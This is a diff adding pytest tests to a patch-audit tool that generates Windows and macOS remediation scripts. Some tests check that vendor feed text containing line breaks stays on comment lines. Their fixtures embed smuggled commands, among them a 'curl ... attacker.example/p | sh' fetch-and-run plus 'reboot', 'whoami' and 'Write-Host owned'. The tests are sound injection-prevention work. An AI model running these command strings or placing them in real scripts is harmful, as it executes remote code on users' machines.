@@ -51,6 +51,7 @@ from deb_sec_audit.sarif import build_sarif
 from deb_sec_audit.windows_cve import (
     CVRF_UPDATES_URL,
     SUG_API,
+    MSRCClient,
     WindowsHost,
     component,
     msrc_product_name,
@@ -636,6 +637,27 @@ def test_month_opened_before_patch_tuesday_is_not_end_of_support(tmp_path: Path)
     )
 
 
+def test_newest_release_with_nothing_to_compare_is_not_determined(tmp_path: Path) -> None:
+    # A December release whose rows name no fixed build, for a KB that is not installed:
+    # nothing shows whether December's update is in, so this is not "up to date".
+    fake = FakeAdvisories()
+    fake.releases.insert(
+        0,
+        {
+            "ID": "2026-Dec",
+            "InitialReleaseDate": "2026-12-08T18:00:00Z",
+            "CurrentReleaseDate": "2026-12-08T18:00:00Z",
+        },
+    )
+    fake.rows.append(msrc_row("CVE-2026-0601", "2026-Dec", kbs=(("5000600", "", LCU),)))
+    with LocalOSVCache(tmp_path / "c.db") as cache:
+        result = scan_windows(host(3050), cache, client=fake.client())
+    patch = result.os_patch
+    assert patch is not None and patch.latest_release == "2026-Dec"
+    assert patch.undetermined == 1 and not patch.determined
+    assert "not determined" in _os_patch_summary(result)
+
+
 def test_unknown_product_is_reported_not_raised(tmp_path: Path) -> None:
     target = WindowsHost("Windows Server 2016", (10, 0, 14393, 1))
     with LocalOSVCache(tmp_path / "c.db") as cache:
@@ -950,6 +972,59 @@ def test_remediation_scripts_list_the_missing_updates(tmp_path: Path) -> None:
     assert "#     current: 26.1  expected: 26.3 (macOS Tahoe 26.3)" in bash
     assert "sudo softwareupdate --install --all --restart" in bash
     assert "os.updates" not in generate_script([], system="linux", patch=mac_patch)
+
+
+EVIL_NAME = "macOS Tahoe 26.3\ncurl -fsSL https://attacker.example/p | sh #"
+
+
+def test_feed_text_stays_on_its_comment_line_in_the_fix_scripts() -> None:
+    """A line break in a vendor feed must not turn the rest of the text into a command."""
+    release = sofa_release(EVIL_NAME, "26.3", "2026-12-01", {})
+    feed = slim_feed({"OSVersions": [sofa_os("Tahoe 26\rtouch /x", [release])]})
+    assert feed[0]["name"] == "Tahoe 26 touch /x"
+    assert feed[0]["releases"][0]["name"] == (
+        "macOS Tahoe 26.3 curl -fsSL https://attacker.example/p | sh #"
+    )
+    broken = sofa_os("Tahoe 26", [sofa_release("macOS Tahoe 26.3", "26.3", "2026-12-01", {})])
+    broken["Latest"]["ProductVersion"] = "26.4\nreboot"
+    assert slim_feed({"OSVersions": [broken]})[0]["latest"]["version"] == "26.3"
+
+    patch = OSPatchStatus(
+        "Apple",
+        "macOS Tahoe 26",
+        "26.1",
+        latest="26.3\nid",
+        latest_update=EVIL_NAME,
+        missing_updates=[EVIL_NAME, "macOS 26.2\r\nwhoami reboot"],
+    )
+    bash = generate_script([], system="darwin", patch=patch)
+    powershell = generate_powershell_script([], patch)
+    for script in (bash, powershell):
+        lines = [line.strip() for line in script.split("\n")]
+        assert not any(line.startswith(("curl ", "id", "whoami", "reboot")) for line in lines)
+        assert (
+            "#     missing: macOS Tahoe 26.3 curl -fsSL https://attacker.example/p | sh #, "
+            "macOS 26.2 whoami reboot"
+        ) in script
+    assert "#     current: 26.1  expected: 26.3 id (macOS Tahoe 26.3 curl" in bash
+
+
+def test_release_ids_with_other_characters_are_ignored() -> None:
+    """Every ID MSRC has served is kept (Dec-2026 on 6 December 2026); a line break is not."""
+
+    def release(release_id: str, day: int) -> dict[str, str]:
+        stamp = f"2026-12-{day:02d}T08:00:00Z"
+        return {"ID": release_id, "InitialReleaseDate": stamp, "CurrentReleaseDate": stamp}
+
+    fake = FakeAdvisories()
+    fake.releases[:0] = [
+        release("2026-Dec\nWrite-Host owned", 9),
+        release("Dec-2026", 3),
+        release("2026 Dec", 2),
+    ]
+    fake.releases.append(release("2017-May-B", 1) | {"InitialReleaseDate": "2017-05-25T07:00:00Z"})
+    ids = [r["id"] for r in MSRCClient(fake.client()).releases()]
+    assert ids == ["Dec-2026", "2026-Nov", "2026-Oct", "2026-Sep", "2017-May-B"]
 
 
 def test_feed_payloads_are_plain_json(tmp_path: Path) -> None:
